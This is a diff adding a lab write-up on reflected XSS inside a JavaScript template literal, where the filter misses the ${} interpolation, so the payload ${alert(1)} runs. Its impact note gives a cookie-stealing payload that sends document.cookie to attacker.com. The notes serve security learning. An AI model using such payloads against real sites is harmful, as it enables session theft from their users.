@@ -478,3 +478,25 @@ Explanation:
 Real-World Impact:
 
 · Escaping quotes and backslashes is not enough if the surrounding HTML tags are not properly sanitized. Attackers can break out of the script tag to execute code.
+
+## 🧪 Lab 20: Reflected XSS into a template literal with angle brackets, single, double quotes, backslash and backticks Unicode-escaped
+
+**Concept:** 
+The application reflects user input inside a JavaScript template literal (e.g., `var searchTerm = \`YOUR_INPUT\`;`). It blocks or escapes almost all special characters including `<`, `>`, `'`, `"`, `\`, and backticks (`` ` ``). However, it fails to block the `${}` syntax, which allows JavaScript evaluation within template literals.
+
+**Methodology:**
+1.  Tested standard breakout payloads and confirmed they were blocked.
+2.  Recognized the context as a template literal.
+3.  Used the `${...}` interpolation syntax to execute code without needing to break out of the string.
+
+**Payload Used:**
+```javascript
+${alert(1)}
+Explanation:
+
+· The ${} syntax in JavaScript template literals evaluates the expression inside it.
+· Since the payload doesn't use any blocked characters, it bypasses the filter and executes alert(1) when the browser processes the template string.
+
+Real-World Impact:
+
+· Modern web applications heavily use template literals. Attackers can exploit this by injecting expressions like ${fetch('https://attacker.com/?c='+document.cookie)} to steal user sessions without using traditional HTML tags.
